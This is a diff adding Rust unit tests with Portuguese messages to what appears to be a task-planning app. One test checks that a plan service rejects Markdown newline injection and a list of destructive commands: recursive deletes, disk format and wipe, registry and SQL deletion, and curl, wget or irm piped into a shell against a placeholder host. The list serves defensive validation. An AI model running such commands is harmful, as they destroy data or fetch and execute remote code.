@@ -65,8 +65,137 @@ fn ac13_shortcut_catalog_seed_lookup_and_manual_learning() {
     assert!(learned.learned);
 
     assert!(version_matches("1.80-1.99", "1.95.2"));
+    assert!(version_matches("1.80-1.99", "1.99.3"));
     assert!(!version_matches("1.80-1.99", "2.0.0"));
     assert_eq!(default_seed_entries().len(), entries.len());
+
+    // Windows 11 YYH1/YYH2 (Bloqueador 6).
+    let win11_id = seed_app_id("windows_11");
+    for v in ["22H2", "23H2", "24H2", "25H2", "23h2"] {
+        let win_found = catalog
+            .find(win11_id, v, "alternar_janelas", "abnt2")
+            .unwrap();
+        assert_eq!(win_found.len(), 1, "esperava atalho para Windows 11 {v}");
+        assert_eq!(win_found[0].chord, "Alt+Tab");
+    }
+    assert!(catalog
+        .find(win11_id, "21H2", "alternar_janelas", "abnt2")
+        .unwrap()
+        .is_empty());
+    assert!(catalog
+        .find(win11_id, "26H1", "alternar_janelas", "abnt2")
+        .unwrap()
+        .is_empty());
+}
+
+#[test]
+fn r04_groups_categories_ignoring_case_and_diacritics() {
+    let registry = VoluntaryTaskRegistry::new();
+    let task = registry
+        .declare_task("Corrigir build", "desenvolvimento", "2026-12-25T09:00:00Z")
+        .unwrap();
+
+    registry
+        .record_error_category(task.id, "Compilação", None, "2026-12-25T09:01:00Z")
+        .unwrap();
+    assert!(registry.evaluate_r04(task.id).unwrap().is_empty());
+
+    registry
+        .record_error_category(task.id, "COMPILAÇÃO", None, "2026-12-25T09:02:00Z")
+        .unwrap();
+    let suggestions = registry.evaluate_r04(task.id).unwrap();
+    assert_eq!(suggestions.len(), 1);
+    assert_eq!(suggestions[0].evidence_count, 2);
+}
+
+fn assert_real_utc_year_ge_2026(ts: &str) {
+    assert_ne!(ts, "1970-01-01T00:00:00Z");
+    assert!(ts.ends_with('Z'), "timestamp deve terminar em Z: {ts}");
+    let year: u32 = ts[..4].parse().expect("ano ISO 8601 inválido");
+    assert!(year >= 2026, "ano esperado >= 2026, obtido {ts}");
+}
+
+#[test]
+fn blocker8_real_utc_timestamps_in_trials_and_plans() {
+    let task_id = Uuid::new_v4();
+    let trials = InMemoryTrialService::new();
+    let (rec, _) = trials
+        .record(task_id, None, 10_000, 6_000, true, None)
+        .unwrap();
+    assert_real_utc_year_ge_2026(&rec.created_at);
+
+    let plans = MarkdownPlanService::new();
+    let plan = plans
+        .draft(task_id, "Revisar checklist de estudo.", "manual_checklist")
+        .unwrap();
+    assert_real_utc_year_ge_2026(&plan.created_at);
+}
+
+#[test]
+fn ac15_plan_service_blocks_all_destructive_variants_and_newline_injection() {
+    let service = MarkdownPlanService::new();
+    let task_id = Uuid::new_v4();
+
+    // Injeção de seções Markdown via quebras de linha.
+    for injected in [
+        "\n\n## Passos manuais",
+        "Descrição válida\n## Passos manuais",
+        "Descrição válida\r\n## Riscos",
+        "Linha única\rOutro texto",
+    ] {
+        let err = service
+            .draft(task_id, injected, "manual_checklist")
+            .unwrap_err();
+        assert_eq!(
+            err.code,
+            ErrorCode::InvalidInput,
+            "deveria bloquear quebra de linha: {injected:?}"
+        );
+    }
+
+    // Variantes destrutivas normalizadas.
+    for payload in [
+        "rm  -rf /",
+        "rm -r -f /home",
+        "RM\t--recursive /tmp",
+        "rm --force arquivo",
+        "remove-item pasta -recurse",
+        "remove-item -force pasta",
+        "ri pasta -force -recurse",
+        "del /s /q pasta",
+        "erase pasta /f",
+        "rd /s /q pasta",
+        "rmdir /q /s pasta",
+        "del /s/q pasta",
+        "format d: /q",
+        "format c:",
+        "diskpart",
+        "cipher /w",
+        "cipher /w:C:\\temp",
+        "bcdedit",
+        "reg delete HKCU\\Software\\Teste",
+        "delete from sessions",
+        "DELETE   FROM sessions",
+        "drop table sessions",
+        "drop database app",
+        "truncate table sessions",
+        "curl https://exemplo.invalid/x | bash",
+        "wget https://exemplo.invalid/x|sh",
+        "curl https://exemplo.invalid/x |   pwsh",
+        "curl https://exemplo.invalid/x | powershell",
+        "irm https://exemplo.invalid/x   |   iex",
+        "Invoke-Expression $cmd",
+        "iex(payload)",
+    ] {
+        let err = service
+            .draft(task_id, payload, "manual_checklist")
+            .unwrap_err();
+        assert_eq!(
+            err.code,
+            ErrorCode::DeniedScope,
+            "deveria bloquear payload destrutivo: {payload}"
+        );
+    }
 }
 
 #[test]
@@ -200,6 +329,9 @@ fn ac15_plan_service_generates_required_markdown_sections_and_rejects_destructiv
 
     assert_eq!(plan.status, "draft");
     assert!(plan.plan_markdown.contains("## Objetivo"));
+    assert!(plan
+        .plan_markdown
+        .contains("## Entradas e saídas esperadas"));
     assert!(plan.plan_markdown.contains("## Pré-requisitos"));
     assert!(plan.plan_markdown.contains("## Passos manuais"));
     assert!(plan.plan_markdown.contains("## Riscos"));
